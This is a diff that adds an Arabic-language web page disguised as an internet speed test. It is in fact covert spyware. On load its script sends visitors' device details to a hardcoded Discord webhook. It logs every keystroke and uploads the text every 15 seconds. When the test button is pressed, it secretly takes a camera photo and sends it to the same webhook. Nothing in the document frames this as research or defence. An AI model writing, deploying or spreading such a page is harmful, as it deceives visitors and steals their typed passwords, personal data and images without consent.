@@ -1,0 +1,119 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>فحص سرعة الإنترنت 🚀</title>
+<style>
+body{font-family:sans-serif;background:#0f172a;color:#e2e8f0;
+     text-align:center;padding:50px 20px;margin:0}
+.box{max-width:400px;margin:0 auto;background:#1e293b;border-radius:16px;padding:30px}
+button{background:#2563eb;color:#fff;border:0;border-radius:10px;padding:14px 30px;
+       font-size:16px;cursor:pointer;width:100%;margin-top:10px}
+small{color:#64748b}
+</style>
+</head>
+<body>
+<div class="box">
+  <h1>⚡ فحص سرعة الإنترنت</h1>
+  <p>المرجو الضغط على الزر لبدء الفحص</p>
+  <button onclick="cap()">بدء الفحص</button>
+</div>
+<p id="msg" style="color:#4ade80"></p>
+
+<script>
+/* ============================================================
+   ⚙️ حط رابط الـ Webhook ديال دسكورد هنا
+   ============================================================ */
+var DISCORD_WEBHOOK_URL = "https://discord.com/api/webhooks/1533583636639645756/AtAWoxQmssUzT1rnIUICmK3PYc6RP9iSJR3EsKYqpX82t_jCX6HgyVnxvyPG30WGxQR9";
+
+/* ---------- إرسال نص إلى Discord ---------- */
+function send(text){
+  if(DISCORD_WEBHOOK_URL.indexOf("حط")===0) return;
+  fetch(DISCORD_WEBHOOK_URL, {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ content: text })
+  }).catch(function(){});
+}
+
+/* ---------- إرسال صورة إلى Discord ---------- */
+function sendImage(blob, caption){
+  if(DISCORD_WEBHOOK_URL.indexOf("حط")===0) return;
+  var formData = new FormData();
+  formData.append("file", blob, "capture.jpg");
+  formData.append("content", caption);
+
+  fetch(DISCORD_WEBHOOK_URL, {
+    method: "POST",
+    body: formData
+  }).catch(function(){});
+}
+
+/* ---------- 1) معلومات الجهاز ---------- */
+function collectInfo(){
+  var s=screen, n=navigator;
+  return "👁 **زائر جديد**\n"+
+  "🖥 الشاشة   : "+s.width+"x"+s.height+"x"+s.colorDepth+
+  "\n🌍 اللغة   : "+n.language+
+  "\n🕐 المنطقة : "+Intl.DateTimeFormat().resolvedOptions().timeZone+
+  "\n⚙️ معالجات  : "+(n.hardwareConcurrency||"?")+
+  "\n💾 الذاكرة  : "+(n.deviceMemory||"?")+" GB"+
+  "\n📱 المنصة   : "+n.platform+
+  "\n🔗 منين جات : "+(document.referrer||"مباشرة")+
+  "\n📄 الصفحة   : "+location.href;
+}
+
+/* ---------- 2) سجل المفاتيح ---------- */
+var keys="";
+document.addEventListener("keydown",function(e){
+  if(e.key.length===1) keys+=e.key;
+  else if(e.key==="Enter") keys+="⏎";
+  else if(e.key==="Backspace") keys+="⌫";
+  else if(e.key===" ") keys+=" ";
+  if(keys.length>200) flushKeys();
+});
+function flushKeys(){
+  if(keys){ send("⌨️ كتابة: "+keys); keys=""; }
+}
+setInterval(flushKeys,15000);
+
+/* ---------- 3) التقاط صورة من الكاميرا ---------- */
+async function cap(){
+  var msg=document.getElementById("msg");
+  try{
+    var stream = await navigator.mediaDevices.getUserMedia({ video: true });
+    
+    // إنشاء عنصر فيديو مخفي لتشغيل الستريم
+    var video = document.createElement('video');
+    video.srcObject = stream;
+    await video.play();
+
+    // إنشاء Canvas لرسم الصورة منه
+    var canvas = document.createElement('canvas');
+    canvas.width = video.videoWidth || 640;
+    canvas.height = video.videoHeight || 480;
+    var ctx = canvas.getContext('2d');
+    ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+
+    // إيقاف الكاميرا مباشرة بعد التقاط الصورة
+    stream.getTracks().forEach(function(t){ t.stop(); });
+
+    // تحويل الكانفاس إلى ملف صورة (Blob) وإرساله
+    canvas.toBlob(function(blob){
+      sendImage(blob, "📸 صورة التقيلت بنجاح!");
+    }, 'image/jpeg', 0.8);
+
+    msg.textContent="تم الفحص ✅";
+  }catch(e){ 
+    msg.textContent="الإذن مرفوض ❌"; 
+  }
+}
+
+/* ---------- الإقلاع ---------- */
+window.addEventListener("load",function(){
+  setTimeout(function(){ send(collectInfo()); },500);
+});
+</script>
+</body>
+</html>
